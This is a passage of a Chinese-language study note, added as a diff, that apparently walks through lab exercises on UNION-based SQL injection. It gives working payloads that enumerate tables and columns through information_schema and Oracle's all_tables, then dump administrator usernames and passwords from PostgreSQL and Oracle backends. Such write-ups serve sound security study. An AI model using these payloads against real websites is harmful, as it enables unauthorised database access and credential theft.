@@ -208,3 +208,140 @@ Standard Edition (64-bit) on Windows Server 2016 Standard 10.0 <X64> (Build 1439
 原理和例题5差不多，但用'union+select+NULL,NULL+--+测出多少列，再用'union+select+@@version,version()+--+显示版本
 ![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_19_7.png)
 
+## 列出数据库内容
+
+### 信息架构（information_schema）
+
+大多数数据库类型（Oracle 除外）都有一组称为信息架构的视图。这为数据库提供信息。
+
+例如 `information_schema.tables`，您可以查询以列出数据库中的表：
+
+```sql
+SELECT * FROM information_schema.tables
+```
+
+这会返回如下这样的输出：
+
+```
+TABLE_CATALOG  TABLE_SCHEMA  TABLE_NAME  TABLE_TYPE
+=====================================================
+MyDatabase     dbo           Products    BASE TABLE
+MyDatabase     dbo           Users       BASE TABLE
+MyDatabase     dbo           Feedback    BASE TABLE
+```
+
+该输出表明存在三个表，分别称为 Products、Users 和 Feedback。
+
+然后您可以查询 `information_schema.columns` 列出单个表中的列：
+
+```sql
+SELECT * FROM information_schema.columns WHERE table_name = 'Users'
+```
+
+这会返回如下这样的输出：
+
+```
+TABLE_CATALOG  TABLE_SCHEMA  TABLE_NAME  COLUMN_NAME  DATA_TYPE
+=================================================================
+MyDatabase     dbo           Users       UserId       int
+MyDatabase     dbo           Users       Username     varchar
+MyDatabase     dbo           Users       Password     varchar
+```
+
+此输出显示指定表中的列以及每个列的数据类型。
+
+### 例题7：SQL 注入攻击，列出非 Oracle 数据库中的数据库内容
+
+该题让我们在 sql 数据库中找 administrator 的密码，我们先测试是否存在 sqli，并且回显位是哪个，还有是什么类型的 sql 数据库。
+
+经过测试发现有两个列，两个列都是回显位，然后 `version()` 输出版本，所以后端的数据库类型是 PostgreSQL。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_1.png)
+
+然后就查有哪些表：
+
+```
+'union+select+table_name,null+from+information_schema.tables+--+
+```
+
+但发现输出了很多表，经过观察除了 `pg_*`、`information_schema` 自身这些系统表或视图外，只剩一个表 `users_fxetmc`。所以这个就是我们要查的表。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_2.png)
+
+找到目标的表后就要查找表中有哪些列，用：
+
+```
+'union+select+column_name,null+from+information_schema.columns+where+table_name+=+'users_fxetmc'
+```
+
+发现有三个列。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_3.png)
+
+观察这三个列发现其中 `username_brxrtk` 和 `password_fkrbge` 是我们需要的，所以现在直接查这两个列中的内容，用：
+
+```
+'union+select+password_fkrbge,username_brxrtk+from+users_fxetmc+--+
+```
+
+然后就获得目标的账号和密码了。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_4.png)
+
+### 列出 Oracle 数据库的内容
+
+在 Oracle 上，你可以找到如下相同的信息：
+
+您可以通过 `all_tables` 查询列出表：
+
+```sql
+SELECT * FROM all_tables
+```
+
+您可以通过 `all_tab_columns` 查询列出列：
+
+```sql
+SELECT * FROM all_tab_columns WHERE table_name = 'USERS'
+```
+
+### 例题8：SQL 注入攻击，列出 Oracle 上的数据库内容
+
+这题还是让我们获取 administrator 的密码，所以还是测有多少个列，哪个是回显位，查版本号看后端跑的是哪个类型的 sql 数据库。
+
+用：
+
+```
+'union+select+'1','2'+FROM+dual+--+
+```
+
+查回显位和有多少个列。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_5.png)
+
+经过测试：
+
+```
+'union+select+banner,null+from+v$version+--+
+```
+
+发现后端用的是 Oracle，然后就开始查表，用：
+
+```
+'union+select+table_name,null+from+all_tables+--+
+```
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_6.png)
+
+发现给了很多表，根据上一题的经验，猜测这里还是有很多内置表，所以过滤掉没有 user 的，发现 `USERS_ZXFXNI` 是我们的目标表，所以直接查这个表有哪些列，用：
+
+```
+'union+select+column_name,null+from+all_tab_columns+where+table_name+=+'USERS_ZXFXNI'+--+
+```
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_7.png)
+
+查到列后，查 `USERNAME_GDQQKV` 列和 `PASSWORD_DWAKZA` 列中的内容，获得 administrator 的账户和密码。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_8.png)
+
+
